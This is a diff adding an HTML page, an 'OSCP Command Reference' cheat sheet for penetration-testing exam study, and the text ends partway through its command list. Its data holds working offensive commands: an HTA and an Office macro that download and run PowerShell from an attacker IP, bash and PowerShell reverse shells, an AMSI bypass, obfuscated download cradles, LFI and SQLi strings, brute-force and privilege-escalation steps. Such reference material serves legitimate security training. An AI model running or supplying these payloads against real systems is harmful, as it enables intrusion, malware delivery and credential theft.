@@ -1,0 +1,1861 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>OSCP Command Reference</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link
+      href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Space+Grotesk:wght@400;500;600&display=swap"
+      rel="stylesheet"
+    />
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css"
+    />
+    <style>
+      :root {
+        --bg: #0d0f14;
+        --bg2: #13161d;
+        --bg3: #1a1d26;
+        --bg4: #21263a;
+        --border: #2a2f42;
+        --border2: #363d56;
+        --text: #e2e8f0;
+        --text2: #8892a4;
+        --text3: #555f75;
+        --green: #00ff9d;
+        --green-dim: #00cc7a;
+        --green-bg: rgba(0, 255, 157, 0.07);
+        --green-border: rgba(0, 255, 157, 0.2);
+        --blue: #4d9fff;
+        --blue-bg: rgba(77, 159, 255, 0.08);
+        --blue-border: rgba(77, 159, 255, 0.2);
+        --amber: #ffb340;
+        --amber-bg: rgba(255, 179, 64, 0.08);
+        --amber-border: rgba(255, 179, 64, 0.2);
+        --red: #ff5555;
+        --mono: "JetBrains Mono", monospace;
+        --sans: "Space Grotesk", sans-serif;
+        --radius: 8px;
+        --radius-lg: 12px;
+      }
+
+      * {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+      }
+
+      body {
+        background: var(--bg);
+        color: var(--text);
+        font-family: var(--sans);
+        font-size: 15px;
+        line-height: 1.6;
+        min-height: 100vh;
+      }
+
+      /* scanline overlay */
+      body::before {
+        content: "";
+        position: fixed;
+        inset: 0;
+        background: repeating-linear-gradient(
+          0deg,
+          transparent,
+          transparent 2px,
+          rgba(0, 0, 0, 0.03) 2px,
+          rgba(0, 0, 0, 0.03) 4px
+        );
+        pointer-events: none;
+        z-index: 1000;
+      }
+
+      .sidebar {
+        position: fixed;
+        left: 0;
+        top: 0;
+        bottom: 0;
+        width: 260px;
+        background: var(--bg2);
+        border-right: 1px solid var(--border);
+        overflow-y: auto;
+        z-index: 100;
+        display: flex;
+        flex-direction: column;
+      }
+
+      .sidebar::-webkit-scrollbar {
+        width: 4px;
+      }
+      .sidebar::-webkit-scrollbar-track {
+        background: transparent;
+      }
+      .sidebar::-webkit-scrollbar-thumb {
+        background: var(--border2);
+        border-radius: 2px;
+      }
+
+      .logo {
+        padding: 24px 20px 20px;
+        border-bottom: 1px solid var(--border);
+      }
+
+      .logo-top {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        margin-bottom: 4px;
+      }
+
+      .logo-icon {
+        width: 32px;
+        height: 32px;
+        background: var(--green-bg);
+        border: 1px solid var(--green-border);
+        border-radius: 6px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: var(--green);
+        font-size: 14px;
+      }
+
+      .logo h1 {
+        font-size: 16px;
+        font-weight: 600;
+        color: var(--text);
+        letter-spacing: -0.01em;
+      }
+
+      .logo p {
+        font-size: 11px;
+        color: var(--text3);
+        font-family: var(--mono);
+        margin-top: 2px;
+      }
+
+      .search-wrap {
+        padding: 16px 16px 12px;
+        border-bottom: 1px solid var(--border);
+      }
+
+      .search-wrap input {
+        width: 100%;
+        background: var(--bg3);
+        border: 1px solid var(--border);
+        border-radius: var(--radius);
+        padding: 8px 12px 8px 34px;
+        color: var(--text);
+        font-family: var(--mono);
+        font-size: 12px;
+        outline: none;
+        transition: border-color 0.2s;
+      }
+
+      .search-wrap input:focus {
+        border-color: var(--green);
+      }
+      .search-wrap input::placeholder {
+        color: var(--text3);
+      }
+
+      .search-icon-wrap {
+        position: relative;
+      }
+
+      .search-icon-wrap i {
+        position: absolute;
+        left: 10px;
+        top: 50%;
+        transform: translateY(-50%);
+        color: var(--text3);
+        font-size: 12px;
+        pointer-events: none;
+      }
+
+      .phase-filters {
+        padding: 12px 16px;
+        border-bottom: 1px solid var(--border);
+        display: flex;
+        flex-direction: column;
+        gap: 4px;
+      }
+
+      .phase-label {
+        font-size: 10px;
+        font-family: var(--mono);
+        color: var(--text3);
+        text-transform: uppercase;
+        letter-spacing: 0.08em;
+        margin-bottom: 6px;
+      }
+
+      .phase-btn {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        padding: 7px 10px;
+        border-radius: var(--radius);
+        border: 1px solid transparent;
+        background: transparent;
+        color: var(--text2);
+        font-family: var(--sans);
+        font-size: 12px;
+        cursor: pointer;
+        transition: all 0.15s;
+        text-align: left;
+        width: 100%;
+      }
+
+      .phase-btn:hover {
+        background: var(--bg3);
+        color: var(--text);
+      }
+
+      .phase-btn.active {
+        background: var(--green-bg);
+        border-color: var(--green-border);
+        color: var(--green);
+      }
+
+      .phase-dot {
+        width: 6px;
+        height: 6px;
+        border-radius: 50%;
+        flex-shrink: 0;
+      }
+
+      .dot-all {
+        background: var(--text2);
+      }
+      .dot-phase1 {
+        background: var(--green);
+      }
+      .dot-phase2 {
+        background: var(--blue);
+      }
+      .dot-phase3 {
+        background: var(--amber);
+      }
+
+      .nav-modules {
+        padding: 12px 16px;
+        flex: 1;
+      }
+
+      .nav-label {
+        font-size: 10px;
+        font-family: var(--mono);
+        color: var(--text3);
+        text-transform: uppercase;
+        letter-spacing: 0.08em;
+        margin-bottom: 8px;
+      }
+
+      .nav-link {
+        display: flex;
+        align-items: center;
+        gap: 8px;
+        padding: 6px 8px;
+        border-radius: 6px;
+        color: var(--text2);
+        font-size: 12px;
+        cursor: pointer;
+        transition: all 0.15s;
+        text-decoration: none;
+      }
+
+      .nav-link:hover {
+        background: var(--bg3);
+        color: var(--text);
+      }
+
+      .nav-link .nav-num {
+        font-family: var(--mono);
+        font-size: 10px;
+        color: var(--text3);
+        min-width: 24px;
+      }
+
+      .books-section {
+        margin: 0 16px 16px;
+        padding: 12px;
+        background: var(--bg3);
+        border: 1px solid var(--border);
+        border-radius: var(--radius-lg);
+      }
+
+      .books-title {
+        font-size: 10px;
+        font-family: var(--mono);
+        color: var(--text3);
+        text-transform: uppercase;
+        letter-spacing: 0.08em;
+        margin-bottom: 10px;
+      }
+
+      .book-item {
+        margin-bottom: 10px;
+        padding-bottom: 10px;
+        border-bottom: 1px solid var(--border);
+      }
+
+      .book-item:last-child {
+        margin-bottom: 0;
+        padding-bottom: 0;
+        border-bottom: none;
+      }
+
+      .book-phase-tag {
+        font-size: 10px;
+        font-family: var(--mono);
+        color: var(--green);
+        margin-bottom: 2px;
+      }
+
+      .book-name {
+        font-size: 12px;
+        font-weight: 500;
+        color: var(--text);
+        line-height: 1.3;
+      }
+
+      .book-when {
+        font-size: 11px;
+        color: var(--text2);
+        margin-top: 2px;
+        line-height: 1.3;
+      }
+
+      /* Main content */
+      .main {
+        margin-left: 260px;
+        padding: 32px;
+        max-width: 960px;
+      }
+
+      .stats-row {
+        display: grid;
+        grid-template-columns: repeat(4, 1fr);
+        gap: 12px;
+        margin-bottom: 32px;
+      }
+
+      .stat-card {
+        background: var(--bg2);
+        border: 1px solid var(--border);
+        border-radius: var(--radius-lg);
+        padding: 16px 20px;
+      }
+
+      .stat-val {
+        font-size: 28px;
+        font-weight: 600;
+        font-family: var(--mono);
+        color: var(--green);
+        line-height: 1;
+      }
+
+      .stat-lbl {
+        font-size: 12px;
+        color: var(--text2);
+        margin-top: 4px;
+        font-family: var(--mono);
+      }
+
+      .section-header {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        margin-bottom: 16px;
+      }
+
+      .section-title {
+        font-size: 12px;
+        font-family: var(--mono);
+        color: var(--text3);
+        text-transform: uppercase;
+        letter-spacing: 0.08em;
+      }
+
+      .section-line {
+        flex: 1;
+        height: 1px;
+        background: var(--border);
+      }
+
+      .modules-grid {
+        display: flex;
+        flex-direction: column;
+        gap: 8px;
+      }
+
+      .mod-card {
+        background: var(--bg2);
+        border: 1px solid var(--border);
+        border-radius: var(--radius-lg);
+        overflow: hidden;
+        transition: border-color 0.2s;
+      }
+
+      .mod-card:hover {
+        border-color: var(--border2);
+      }
+
+      .mod-header {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        padding: 14px 18px;
+        cursor: pointer;
+        user-select: none;
+      }
+
+      .mod-num {
+        font-family: var(--mono);
+        font-size: 11px;
+        color: var(--text3);
+        min-width: 30px;
+      }
+
+      .mod-title {
+        font-size: 14px;
+        font-weight: 500;
+        color: var(--text);
+        flex: 1;
+      }
+
+      .phase-tag {
+        font-size: 10px;
+        font-family: var(--mono);
+        padding: 3px 8px;
+        border-radius: 4px;
+        font-weight: 500;
+      }
+
+      .tag-phase1 {
+        background: var(--green-bg);
+        color: var(--green);
+        border: 1px solid var(--green-border);
+      }
+      .tag-phase2 {
+        background: var(--blue-bg);
+        color: var(--blue);
+        border: 1px solid var(--blue-border);
+      }
+      .tag-phase3 {
+        background: var(--amber-bg);
+        color: var(--amber);
+        border: 1px solid var(--amber-border);
+      }
+
+      .chevron {
+        color: var(--text3);
+        font-size: 12px;
+        transition: transform 0.2s;
+      }
+
+      .chevron.open {
+        transform: rotate(180deg);
+      }
+
+      .mod-body {
+        display: none;
+        border-top: 1px solid var(--border);
+        padding: 16px 18px;
+      }
+
+      .mod-body.open {
+        display: block;
+      }
+
+      .cmd-section {
+        margin-bottom: 16px;
+      }
+      .cmd-section:last-child {
+        margin-bottom: 0;
+      }
+
+      .cmd-section-title {
+        font-size: 10px;
+        font-family: var(--mono);
+        color: var(--text3);
+        text-transform: uppercase;
+        letter-spacing: 0.08em;
+        margin-bottom: 8px;
+      }
+
+      .cmd-list {
+        display: flex;
+        flex-direction: column;
+        gap: 4px;
+      }
+
+      .cmd-item {
+        display: flex;
+        align-items: flex-start;
+        gap: 10px;
+        padding: 8px 12px;
+        background: var(--bg3);
+        border: 1px solid var(--border);
+        border-radius: var(--radius);
+        transition: border-color 0.15s;
+      }
+
+      .cmd-item:hover {
+        border-color: var(--border2);
+      }
+
+      .cmd-content {
+        flex: 1;
+        min-width: 0;
+      }
+
+      .cmd-code {
+        font-family: var(--mono);
+        font-size: 12px;
+        color: var(--green);
+        line-height: 1.5;
+        white-space: pre-wrap;
+        overflow-wrap: anywhere;
+        word-break: break-word;
+        max-width: 100%;
+      }
+      .cmd-code.collapsed {
+        display: -webkit-box;
+        -webkit-line-clamp: 2;
+        -webkit-box-orient: vertical;
+        overflow: hidden;
+        white-space: pre-wrap;
+      }
+      .cmd-expand {
+        font-size: 11px;
+        color: var(--text3);
+        cursor: pointer;
+        background: none;
+        border: none;
+        padding: 2px 0 0;
+        font-family: var(--mono);
+        display: block;
+      }
+      .cmd-expand:hover {
+        color: var(--green);
+      }
+
+      .cmd-note {
+        font-size: 11px;
+        color: var(--text2);
+        margin-top: 2px;
+        line-height: 1.4;
+      }
+
+      .copy-btn {
+        background: none;
+        border: 1px solid transparent;
+        border-radius: 4px;
+        color: var(--text3);
+        cursor: pointer;
+        padding: 2px 6px;
+        font-size: 11px;
+        font-family: var(--mono);
+        flex-shrink: 0;
+        transition: all 0.15s;
+        margin-top: 1px;
+      }
+
+      .copy-btn:hover {
+        background: var(--bg4);
+        border-color: var(--border2);
+        color: var(--text);
+      }
+
+      .copy-btn.copied {
+        color: var(--green);
+        border-color: var(--green-border);
+      }
+
+      .empty-state {
+        text-align: center;
+        padding: 64px 32px;
+        color: var(--text3);
+        font-family: var(--mono);
+        font-size: 13px;
+      }
+
+      .empty-state i {
+        font-size: 32px;
+        display: block;
+        margin-bottom: 12px;
+        color: var(--border2);
+      }
+
+      /* scrollbar */
+      ::-webkit-scrollbar {
+        width: 6px;
+      }
+      ::-webkit-scrollbar-track {
+        background: transparent;
+      }
+      ::-webkit-scrollbar-thumb {
+        background: var(--border2);
+        border-radius: 3px;
+      }
+
+      @media (max-width: 768px) {
+        .sidebar {
+          transform: translateX(-100%);
+        }
+        .main {
+          margin-left: 0;
+          padding: 16px;
+        }
+        .stats-row {
+          grid-template-columns: repeat(2, 1fr);
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <aside class="sidebar">
+      <div class="logo">
+        <div class="logo-top">
+          <div class="logo-icon"><i class="fa-solid fa-terminal"></i></div>
+          <div>
+            <h1>OSCP Reference</h1>
+          </div>
+        </div>
+        <p>// command center</p>
+      </div>
+
+      <div class="search-wrap">
+        <div class="search-icon-wrap">
+          <i class="fa-solid fa-magnifying-glass"></i>
+          <input
+            type="text"
+            id="search"
+            placeholder="search commands..."
+            oninput="filterAll()"
+          />
+        </div>
+      </div>
+
+      <div class="phase-filters">
+        <div class="phase-label">filter by phase</div>
+        <button class="phase-btn active" onclick="setPhase('all', this)">
+          <span class="phase-dot dot-all"></span> All modules
+        </button>
+        <button class="phase-btn" onclick="setPhase('phase1', this)">
+          <span class="phase-dot dot-phase1"></span> Phase 1 — HTB Academy
+        </button>
+        <button class="phase-btn" onclick="setPhase('phase2', this)">
+          <span class="phase-dot dot-phase2"></span> Phase 2 — PG Practice
+        </button>
+        <button class="phase-btn" onclick="setPhase('phase3', this)">
+          <span class="phase-dot dot-phase3"></span> Phase 3 — Exam ready
+        </button>
+      </div>
+
+      <div class="nav-modules">
+        <div class="nav-label">jump to module</div>
+        <div id="nav-links"></div>
+      </div>
+
+      <div class="books-section">
+        <div class="books-title">reading schedule</div>
+        <div class="book-item">
+          <div class="book-phase-tag">// phase 1</div>
+          <div class="book-name">Penetration Testing — Georgia Weidman</div>
+          <div class="book-when">
+            Read alongside HTB Academy. Full kill-chain methodology.
+          </div>
+        </div>
+        <div class="book-item">
+          <div class="book-phase-tag">// phase 2</div>
+          <div class="book-name">The Hacker Playbook 3 — Peter Kim</div>
+          <div class="book-when">
+            Before AD machines on PG Practice. Real-world AD attack chains.
+          </div>
+        </div>
+      </div>
+    </aside>
+
+    <main class="main">
+      <div class="stats-row">
+        <div class="stat-card">
+          <div class="stat-val" id="total-cmds">0</div>
+          <div class="stat-lbl">// commands</div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-val" id="total-mods">0</div>
+          <div class="stat-lbl">// modules</div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-val">3</div>
+          <div class="stat-lbl">// phases</div>
+        </div>
+        <div class="stat-card">
+          <div class="stat-val">24h</div>
+          <div class="stat-lbl">// exam window</div>
+        </div>
+      </div>
+
+      <div class="section-header">
+        <span class="section-title">modules</span>
+        <div class="section-line"></div>
+      </div>
+
+      <div class="modules-grid" id="modules-list"></div>
+    </main>
+
+    <script>
+      const DATA = [
+        {
+          num: "06",
+          title: "Information gathering",
+          phase: "phase1",
+          sections: [
+            {
+              title: "passive recon",
+              cmds: [
+                { cmd: "whois target.com", note: "domain registration info" },
+                { cmd: "host target.com", note: "DNS lookup" },
+                { cmd: "host -t mx target.com", note: "mail server records" },
+                { cmd: "host -t txt target.com", note: "TXT records" },
+              ],
+            },
+            {
+              title: "active recon",
+              cmds: [
+                { cmd: "nmap -sn 10.10.10.0/24", note: "host discovery sweep" },
+                {
+                  cmd: "nmap -p- --min-rate 5000 -oN full.txt 10.10.10.1",
+                  note: "all ports fast scan",
+                },
+                {
+                  cmd: "nmap -sV -sC -p 22,80,443 -oN svc.txt 10.10.10.1",
+                  note: "service + default scripts on open ports",
+                },
+                {
+                  cmd: "nmap -A --script=vuln 10.10.10.1",
+                  note: "aggressive + vuln scripts",
+                },
+                {
+                  cmd: "nmap -sU --top-ports 20 10.10.10.1",
+                  note: "top UDP ports",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "07",
+          title: "Vulnerability scanning",
+          phase: "phase1",
+          sections: [
+            {
+              title: "web scanning",
+              cmds: [
+                {
+                  cmd: "nikto -h http://10.10.10.1",
+                  note: "web vulnerability scanner",
+                },
+                {
+                  cmd: "gobuster dir -u http://10.10.10.1 -w /usr/share/wordlists/dirb/common.txt",
+                  note: "directory brute force",
+                },
+                {
+                  cmd: "gobuster dir -u http://10.10.10.1 -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt -x php,txt,html",
+                  note: "with extensions",
+                },
+                {
+                  cmd: "feroxbuster -u http://10.10.10.1 -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt",
+                  note: "recursive dir fuzzing",
+                },
+              ],
+            },
+            {
+              title: "service scanning",
+              cmds: [
+                {
+                  cmd: "enum4linux -a 10.10.10.1",
+                  note: "SMB/NetBIOS enumeration",
+                },
+                {
+                  cmd: "smbclient -L //10.10.10.1 -N",
+                  note: "list SMB shares anonymously",
+                },
+                { cmd: "smbmap -H 10.10.10.1", note: "SMB share permissions" },
+                { cmd: "showmount -e 10.10.10.1", note: "NFS export list" },
+              ],
+            },
+          ],
+        },
+        {
+          num: "08-10",
+          title: "Web application attacks",
+          phase: "phase1",
+          sections: [
+            {
+              title: "LFI / directory traversal",
+              cmds: [
+                { cmd: "../../../etc/passwd", note: "basic LFI test string" },
+                {
+                  cmd: "php://filter/convert.base64-encode/resource=index.php",
+                  note: "PHP filter to read source",
+                },
+                {
+                  cmd: "curl 'http://10.10.10.1/page.php?file=../../../../etc/passwd'",
+                  note: "LFI via curl",
+                },
+              ],
+            },
+            {
+              title: "file upload bypass",
+              cmds: [
+                {
+                  cmd: "Content-Type: image/jpeg  (with .php extension)",
+                  note: "MIME type bypass in Burp",
+                },
+                {
+                  cmd: "shell.php%00.jpg",
+                  note: "null byte truncation (older PHP)",
+                },
+                { cmd: "shell.pHp", note: "mixed case extension bypass" },
+              ],
+            },
+            {
+              title: "command injection",
+              cmds: [
+                { cmd: "; id", note: "command separator test" },
+                { cmd: "| id", note: "pipe test" },
+                { cmd: "' OR 1=1-- -", note: "basic SQLi auth bypass" },
+                {
+                  cmd: "' UNION SELECT NULL,NULL,NULL-- -",
+                  note: "SQLi column count test",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "11-12",
+          title: "Client-side attacks & phishing",
+          phase: "phase1",
+          sections: [
+            {
+              title: "HTA payloads",
+              cmds: [
+                {
+                  cmd: "<script language=VBScript>\nSet objShell = CreateObject(Wscript.Shell)\nobjShell.Run powershell -nop -w hidden -e BASE64PAYLOAD\n<\/script>",
+                  note: "HTA file — host on HTTP server, send link to victim (paste into .hta file)",
+                },
+                {
+                  cmd: "python3 -m http.server 80",
+                  note: "serve HTA file — victim opens URL in browser",
+                },
+              ],
+            },
+            {
+              title: "macro payloads (Office)",
+              cmds: [
+                {
+                  cmd: "Sub AutoOpen()\n  Shell Chr(34) + powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString(http://10.10.14.1/shell.ps1) + Chr(34)\nEnd Sub",
+                  note: "Word/Excel AutoOpen macro — paste into VBA editor",
+                },
+                {
+                  cmd: "python3 -c \"import base64,sys; print(base64.b64encode(sys.argv[1].encode('utf-16-le')).decode())\" 'COMMAND'",
+                  note: "base64 encode PowerShell command for macro",
+                },
+              ],
+            },
+            {
+              title: "manual reverse shells for delivery",
+              cmds: [
+                {
+                  cmd: "bash -i >& /dev/tcp/10.10.14.1/4444 0>&1",
+                  note: "bash — embed in any script/macro",
+                },
+                {
+                  cmd: "powershell -nop -w hidden -c \"$c=New-Object Net.Sockets.TCPClient('10.10.14.1',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+'PS '+(pwd).Path+'> ';$sb=([text.encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()\"",
+                  note: "PowerShell reverse shell — embed in macro or HTA",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "13-14",
+          title: "Locating & fixing exploits",
+          phase: "phase1",
+          sections: [
+            {
+              title: "finding exploits",
+              cmds: [
+                {
+                  cmd: "searchsploit apache 2.4",
+                  note: "search ExploitDB locally",
+                },
+                {
+                  cmd: "searchsploit -m 12345",
+                  note: "copy exploit to current dir",
+                },
+                {
+                  cmd: "searchsploit -x 12345",
+                  note: "view exploit without copying",
+                },
+              ],
+            },
+            {
+              title: "compiling / fixing",
+              cmds: [
+                { cmd: "gcc exploit.c -o exploit", note: "compile C exploit" },
+                {
+                  cmd: "gcc -m32 exploit.c -o exploit",
+                  note: "compile 32-bit",
+                },
+                { cmd: "python3 exploit.py", note: "run Python exploit" },
+                {
+                  cmd: "x86_64-w64-mingw32-gcc exploit.c -o exploit.exe",
+                  note: "cross-compile for Windows",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "15",
+          title: "Antivirus evasion",
+          phase: "phase1",
+          sections: [
+            {
+              title: "PowerShell obfuscation",
+              cmds: [
+                {
+                  cmd: "powershell -nop -enc BASE64STRING",
+                  note: "run base64-encoded PowerShell — bypasses many detections",
+                },
+                {
+                  cmd: "$c='IE'+'X'; &($c) (New-Object Net.WebClient).DownloadString('http://10.10.14.1/s.ps1')",
+                  note: "string concat to break signatures",
+                },
+                {
+                  cmd: "powershell -w hidden -nop -noni -ep bypass -c '...'",
+                  note: "full stealth flags — hidden window, no profile, no interactive",
+                },
+              ],
+            },
+            {
+              title: "AMSI bypass",
+              cmds: [
+                {
+                  cmd: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)",
+                  note: "disable AMSI in current PS session — run before loading tools",
+                },
+              ],
+            },
+            {
+              title: "execution policy bypass",
+              cmds: [
+                {
+                  cmd: "powershell -ep bypass -c '...'",
+                  note: "bypass execution policy flag",
+                },
+                {
+                  cmd: "Set-ExecutionPolicy Bypass -Scope Process -Force",
+                  note: "set for current process only",
+                },
+              ],
+            },
+            {
+              title: "binary obfuscation",
+              cmds: [
+                {
+                  cmd: "upx --best shell.exe -o packed.exe",
+                  note: "UPX packing — changes signature",
+                },
+                {
+                  cmd: "python3 -c \"import base64; print(base64.b64encode(open('shell.exe','rb').read()).decode())\"",
+                  note: "base64 encode binary",
+                },
+                {
+                  cmd: "certutil -encode shell.exe shell.b64",
+                  note: "certutil base64 encode on Windows",
+                },
+                {
+                  cmd: "certutil -decode shell.b64 shell.exe",
+                  note: "certutil base64 decode on Windows",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "16",
+          title: "Password attacks",
+          phase: "phase1",
+          sections: [
+            {
+              title: "online brute force",
+              cmds: [
+                {
+                  cmd: "hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://10.10.10.1",
+                  note: "FTP brute force",
+                },
+                {
+                  cmd: "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.1",
+                  note: "SSH with user list",
+                },
+                {
+                  cmd: "hydra -l admin -P rockyou.txt http-post-form '/login:user=^USER^&pass=^PASS^:Invalid'",
+                  note: "HTTP POST form",
+                },
+              ],
+            },
+            {
+              title: "offline cracking",
+              cmds: [
+                {
+                  cmd: "hashcat -m 1000 hash.txt rockyou.txt",
+                  note: "NTLM hash (-m 1000)",
+                },
+                {
+                  cmd: "hashcat -m 0 hash.txt rockyou.txt",
+                  note: "MD5 hash (-m 0)",
+                },
+                {
+                  cmd: "hashcat -m 1800 hash.txt rockyou.txt",
+                  note: "SHA-512 crypt (-m 1800) — Linux /etc/shadow",
+                },
+                {
+                  cmd: "john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt",
+                  note: "John the Ripper",
+                },
+                {
+                  cmd: "john --format=NT hash.txt",
+                  note: "John with format flag",
+                },
+              ],
+            },
+            {
+              title: "useful wordlists",
+              cmds: [
+                {
+                  cmd: "/usr/share/wordlists/rockyou.txt",
+                  note: "standard password list",
+                },
+                {
+                  cmd: "/usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-10000.txt",
+                  note: "top 10k passwords",
+                },
+                {
+                  cmd: "/usr/share/seclists/Usernames/Names/names.txt",
+                  note: "username list",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "17",
+          title: "Windows privilege escalation",
+          phase: "phase2",
+          sections: [
+            {
+              title: "enumeration",
+              cmds: [
+                {
+                  cmd: "whoami /all",
+                  note: "current user + privileges + groups — run this first always",
+                },
+                {
+                  cmd: "net localgroup administrators",
+                  note: "local admin members",
+                },
+                { cmd: "systeminfo", note: "OS, patches, architecture" },
+                { cmd: "wmic qfe list brief", note: "installed hotfixes" },
+                { cmd: "tasklist /SVC", note: "running services" },
+                { cmd: "netstat -ano", note: "open ports + PIDs" },
+                {
+                  cmd: 'icacls "C:\\Program Files\\VulnSvc"',
+                  note: "check folder permissions",
+                },
+              ],
+            },
+            {
+              title: "automated tools",
+              cmds: [
+                {
+                  cmd: "winpeas.exe",
+                  note: "upload and run — highlights all findings in colour",
+                },
+                {
+                  cmd: 'powershell -ep bypass -c "Import-Module .\\PowerUp.ps1; Invoke-AllChecks"',
+                  note: "PowerUp privesc checks",
+                },
+                {
+                  cmd: "seatbelt.exe -group=all",
+                  note: "comprehensive Windows security checks",
+                },
+              ],
+            },
+            {
+              title: "token impersonation",
+              cmds: [
+                {
+                  cmd: "whoami /priv  (look for SeImpersonatePrivilege)",
+                  note: "check for impersonation rights",
+                },
+                {
+                  cmd: ".\\PrintSpoofer64.exe -i -c cmd",
+                  note: "SeImpersonatePrivilege → SYSTEM",
+                },
+                {
+                  cmd: '.\\GodPotato.exe -cmd "cmd /c whoami"',
+                  note: "potato variant for newer Windows",
+                },
+              ],
+            },
+            {
+              title: "service exploitation",
+              cmds: [
+                { cmd: "sc query", note: "list all services" },
+                {
+                  cmd: 'sc config VulnSvc binpath= "C:\\temp\\shell.exe"',
+                  note: "replace service binary path",
+                },
+                {
+                  cmd: "sc stop VulnSvc && sc start VulnSvc",
+                  note: "restart service to trigger payload",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "18",
+          title: "Linux privilege escalation",
+          phase: "phase2",
+          sections: [
+            {
+              title: "first checks — always run these",
+              cmds: [
+                { cmd: "id && whoami", note: "current user and groups" },
+                {
+                  cmd: "sudo -l",
+                  note: "sudo permissions — ALWAYS check first",
+                },
+                {
+                  cmd: "find / -perm -u=s -type f 2>/dev/null",
+                  note: "SUID binaries — check GTFOBins",
+                },
+                {
+                  cmd: "cat /etc/crontab && ls -la /etc/cron*",
+                  note: "cron jobs",
+                },
+                { cmd: "uname -a", note: "kernel version" },
+                {
+                  cmd: "cat /etc/passwd | grep -v nologin",
+                  note: "users with shells",
+                },
+              ],
+            },
+            {
+              title: "automated tools",
+              cmds: [
+                {
+                  cmd: "./linpeas.sh | tee linpeas.out",
+                  note: "full Linux enum — saves output for review",
+                },
+                {
+                  cmd: "./linux-exploit-suggester.sh",
+                  note: "kernel exploit suggestions",
+                },
+              ],
+            },
+            {
+              title: "common vectors",
+              cmds: [
+                {
+                  cmd: "gtfobins.github.io",
+                  note: "if a SUID/sudo binary is listed here, it's exploitable",
+                },
+                {
+                  cmd: "find / -writable -type f 2>/dev/null | grep -v proc",
+                  note: "writable files",
+                },
+                { cmd: "env | grep PATH", note: "check PATH for hijacking" },
+                {
+                  cmd: "sudo -u#-1 /bin/bash",
+                  note: "CVE-2019-14287 sudo bypass",
+                },
+              ],
+            },
+            {
+              title: "shell upgrades",
+              cmds: [
+                {
+                  cmd: "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+                  note: "step 1 — PTY spawn",
+                },
+                {
+                  cmd: "Ctrl+Z  →  stty raw -echo  →  fg  →  export TERM=xterm",
+                  note: "step 2 — full interactive TTY",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "19-20",
+          title: "Port redirection & tunneling",
+          phase: "phase2",
+          sections: [
+            {
+              title: "SSH tunneling",
+              cmds: [
+                {
+                  cmd: "ssh -L 8080:127.0.0.1:80 user@10.10.10.1",
+                  note: "local forward — access target :80 at localhost:8080",
+                },
+                {
+                  cmd: "ssh -R 4444:127.0.0.1:4444 user@10.10.10.1",
+                  note: "remote port forward",
+                },
+                {
+                  cmd: "ssh -D 1080 user@10.10.10.1",
+                  note: "dynamic SOCKS proxy",
+                },
+                {
+                  cmd: "ssh -N -f -L 8080:127.0.0.1:80 user@10.10.10.1",
+                  note: "-N no shell, -f background",
+                },
+              ],
+            },
+            {
+              title: "chisel",
+              cmds: [
+                {
+                  cmd: "./chisel server -p 8888 --reverse",
+                  note: "attacker — start reverse server",
+                },
+                {
+                  cmd: "./chisel client 10.10.14.1:8888 R:socks",
+                  note: "victim — connect back + SOCKS proxy",
+                },
+                {
+                  cmd: "./chisel client 10.10.14.1:8888 R:8080:127.0.0.1:80",
+                  note: "victim — forward specific port",
+                },
+              ],
+            },
+            {
+              title: "ligolo-ng",
+              cmds: [
+                {
+                  cmd: "./proxy -selfcert",
+                  note: "attacker — start proxy listener",
+                },
+                {
+                  cmd: "./agent -connect 10.10.14.1:11601 -ignore-cert",
+                  note: "victim — connect agent",
+                },
+                {
+                  cmd: "interface_create  →  start  (in ligolo console)",
+                  note: "activate tunnel after agent connects",
+                },
+              ],
+            },
+            {
+              title: "proxychains",
+              cmds: [
+                {
+                  cmd: "proxychains nmap -sT -Pn 172.16.1.0/24",
+                  note: "scan through SOCKS proxy",
+                },
+                {
+                  cmd: "proxychains4 -q curl http://172.16.1.10",
+                  note: "web request through proxy",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "21",
+          title: "Manual exploitation & post-exploitation",
+          phase: "phase2",
+          sections: [
+            {
+              title: "manual shell catchers",
+              cmds: [
+                {
+                  cmd: "nc -lvnp 4444",
+                  note: "netcat listener — catch any reverse shell",
+                },
+                {
+                  cmd: "rlwrap nc -lvnp 4444",
+                  note: "with readline support — arrow keys + history",
+                },
+                {
+                  cmd: "socat TCP-LISTEN:4444,reuseaddr,fork STDOUT",
+                  note: "socat listener",
+                },
+                {
